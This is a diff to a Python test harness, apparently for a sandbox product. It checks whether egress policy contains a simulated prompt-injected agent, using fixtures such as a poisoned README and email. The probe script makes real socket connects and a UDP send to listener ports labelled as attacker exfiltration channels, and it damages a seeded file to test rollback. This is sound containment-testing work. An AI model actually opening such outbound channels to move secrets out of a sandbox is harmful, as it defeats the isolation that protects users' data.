@@ -7,19 +7,23 @@ fixtures x egress off/allowlist = 8 runs -- executes inside real
 machines forked from one point, and the simulated poisoned agent's
 exfiltration attempts are real socket connects from inside the branch:
 
-  tcp 1.1.1.1:443   (attacker, not allowlisted)
-  tcp 1.1.1.1:80    (attacker, not allowlisted)
-  udp 1.1.1.1:53    (DNS-style, waits for a reply)
-  tcp 8.8.8.8:8443  (allowlisted range, non-allowlisted port)
+  tcp <host>:18082  (attacker listener, not allowlisted)
+  tcp <host>:18083  (attacker listener, not allowlisted)
+  udp <host>:18053  (DNS-style echo, waits for a reply)
+  tcp <host>:18081  (allowlisted address, non-allowlisted port)
 
-1.1.1.1 / 8.8.8.8 are real reachable anycast resolvers, chosen so a
-blocked connect means policy blocked it, not that the target does not
-exist. Two controls keep the measurement honest:
+<host> is the cluster host itself (the VIRTAX_API address): this
+script starts real listeners there, so a blocked connect means policy
+blocked it, not that the target does not exist or that the runner has
+no NAT to the public internet (measured 23 Dec 2026 run 51236881991:
+even egress=open branches could not reach 1.1.1.1/8.8.8.8, so public
+targets cannot distinguish policy from no-NAT on this runner). Two
+controls keep the measurement honest:
 
   * open-egress control: the same connects from an egress=open branch
     must succeed (the channels work when policy allows them);
-  * allowlist positive control: tcp 8.8.8.8:443 from an allowlist
-    branch (allow 8.8.8.8/32 tcp 443) must succeed.
+  * allowlist positive control: tcp <host>:18080 from an allowlist
+    branch (allow <host>/32 tcp 18080) must succeed.
 
 Each run also damages a file and leaves a marker; diff must expose it,
 and rollback from the point must restore the seeded files byte-for-byte
@@ -39,7 +43,10 @@ behave. Prints one REAL-HARNESS JSON line with the full result.
 from __future__ import annotations
 
 import json
+import os
+import socket
 import sys
+import threading
 import time
 from pathlib import Path
 
@@ -54,9 +61,11 @@ SEED = {
     "/workspace/important.txt": b"important work, do not delete\n",
     "/workspace/task.txt": b"summarise the attached document\n",
 }
-ATTACKER_IP = "1.1.1.1"        # real reachable, never allowlisted
-ALLOWED_CIDR = "8.8.8.8/32"    # the allowlist preset under test
-ALLOWED_IP = "8.8.8.8"
+# Listener ports on the cluster host (started by this script).
+ALLOWED_PORT = 18080
+WRONG_PORT = 18081
+ATTACKER_PORTS = (18082, 18083)
+UDP_PORT = 18053
 
 # Representative subset of the 8 fake-matrix fixtures (same names).
 FIXTURES = ("poisoned-readme", "poisoned-email",
@@ -68,38 +77,91 @@ DAMAGE = {"poisoned-readme": "delete", "poisoned-email": "delete",
 # Runs inside the branch. Prints one JSON object: channel -> outcome.
 # "connected"/"replied" means bytes could leave; anything else is the
 # policy (or the network) refusing. Short timeouts keep 8 runs fast.
-PROBE = r"""
-import json, socket, sys
-out = {}
-def tcp(name, ip, port):
-    s = socket.socket(); s.settimeout(4)
+def _probe_script(host: str) -> str:
+    return f"""
+import json, socket
+out = {{}}
+def tcp(name, port):
+    s = socket.socket(); s.settimeout(3)
     try:
-        s.connect((ip, port)); out[name] = "connected"
+        s.connect(({host!r}, port)); out[name] = "connected"
     except Exception as e:
         out[name] = type(e).__name__
     finally:
         s.close()
-def udp_dns(name, ip):
-    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM); s.settimeout(4)
-    # minimal DNS query for example.com A
-    q = bytes.fromhex("123401000001000000000000076578616d706c6503636f6d0000010001")
+def udp_echo(name, port):
+    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM); s.settimeout(3)
     try:
-        s.sendto(q, (ip, 53)); s.recvfrom(512); out[name] = "replied"
+        s.sendto(b"canary-probe", ({host!r}, port))
+        s.recvfrom(512); out[name] = "replied"
     except Exception as e:
         out[name] = type(e).__name__
     finally:
         s.close()
-tcp("https-attacker", "1.1.1.1", 443)
-tcp("http-attacker", "1.1.1.1", 80)
-udp_dns("dns-udp-attacker", "1.1.1.1")
-tcp("https-allowlisted-range-wrong-port", "8.8.8.8", 8443)
-tcp("allowed-https", "8.8.8.8", 443)
+tcp("https-attacker", {ATTACKER_PORTS[0]})
+tcp("http-attacker", {ATTACKER_PORTS[1]})
+udp_echo("dns-udp-attacker", {UDP_PORT})
+tcp("https-allowlisted-range-wrong-port", {WRONG_PORT})
+tcp("allowed-https", {ALLOWED_PORT})
 print(json.dumps(out))
 """
 
 
-def _probe(box, branch) -> dict:
-    result = box.run(branch, ["python3", "-c", PROBE], timeout=60)
+def _host() -> str:
+    host = os.environ.get("BRANCHBOX_PROBE_HOST") or os.environ.get(
+        "VIRTAX_API", "")
+    host = host.replace("https://", "").split("/")[0].split(":")[0]
+    if not host:
+        raise RuntimeError("set VIRTAX_API or BRANCHBOX_PROBE_HOST")
+    return host
+
+
+class _Listeners:
+    """Real TCP/UDP listeners on the cluster host for the probe."""
+
+    def __init__(self):
+        self._sockets = []
+        self._stop = threading.Event()
+        for port in (ALLOWED_PORT, WRONG_PORT, *ATTACKER_PORTS):
+            srv = socket.socket()
+            srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+            srv.bind(("0.0.0.0", port)); srv.listen(16); srv.settimeout(0.5)
+            self._sockets.append(srv)
+            threading.Thread(target=self._accept, args=(srv,),
+                             daemon=True).start()
+        udp = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        udp.bind(("0.0.0.0", UDP_PORT)); udp.settimeout(0.5)
+        self._sockets.append(udp)
+        threading.Thread(target=self._echo, args=(udp,),
+                         daemon=True).start()
+
+    def _accept(self, srv):
+        while not self._stop.is_set():
+            try:
+                conn, _ = srv.accept(); conn.close()
+            except OSError:
+                pass
+
+    def _echo(self, udp):
+        while not self._stop.is_set():
+            try:
+                data, addr = udp.recvfrom(512)
+                udp.sendto(data, addr)
+            except OSError:
+                pass
+
+    def close(self):
+        self._stop.set()
+        for srv in self._sockets:
+            try:
+                srv.close()
+            except OSError:
+                pass
+
+
+def _probe(box, branch, host) -> dict:
+    result = box.run(branch, ["python3", "-c", _probe_script(host)],
+                     timeout=60)
     for line in result.text.splitlines():
         line = line.strip()
         if line.startswith("{"):
@@ -146,6 +208,11 @@ def run_real_matrix(box=None) -> dict:
     own = box is None
     if own:
         box = Branchbox(connect(), default_ttl=1800)
+    host = _host()
+    listeners = _Listeners()
+    print(f"probe host {host} listeners tcp "
+          f"{ALLOWED_PORT}/{WRONG_PORT}/{ATTACKER_PORTS} udp {UDP_PORT}",
+          flush=True)
     sandbox, point, checkpoint_s = _seeded(box)
     bench = {"checkpoint_s": round(checkpoint_s, 3), "fork_s": []}
     results = []
@@ -155,14 +222,14 @@ def run_real_matrix(box=None) -> dict:
                 started = time.monotonic()
                 clean, attempt = box.fork(
                     point, 2, prefix=f"pi-{fixture[9:]}-{preset}",
-                    egresses=["off", preset], allow=[ALLOWED_CIDR])
+                    egresses=["off", preset], allow=[(f"{host}/32", [ALLOWED_PORT])])
                 fork_s = time.monotonic() - started
                 bench["fork_s"].append(round(fork_s, 3))
                 fs = box.client.machine.fs
                 secret = fs.read(attempt.machine,
                                  "/workspace/secret.txt")
                 assert secret == CANARY
-                probe = _probe(box, attempt)
+                probe = _probe(box, attempt, host)
                 channels = {k: v for k, v in probe.items()
                             if k != "allowed-https"}
                 blocked = sum(1 for v in channels.values()
@@ -219,14 +286,15 @@ def run_real_matrix(box=None) -> dict:
         (open_branch,) = box.fork(point, 1, prefix="pi-open-control",
                                   egress="open")
         bench["fork_s"].append(round(time.monotonic() - started, 3))
-        open_probe = _probe(box, open_branch)
+        open_probe = _probe(box, open_branch, host)
         box.discard(open_branch)
         (allow_branch,) = box.fork(point, 1, prefix="pi-allow-control",
                                    egress="allowlist",
-                                   allow=[ALLOWED_CIDR])
-        allow_probe = _probe(box, allow_branch)
+                                   allow=[(f"{host}/32", [ALLOWED_PORT])])
+        allow_probe = _probe(box, allow_branch, host)
         box.discard(allow_branch)
     finally:
+        listeners.close()
         try:
             box.client.machine.stop(sandbox, force=True, wait=True)
         except Exception:
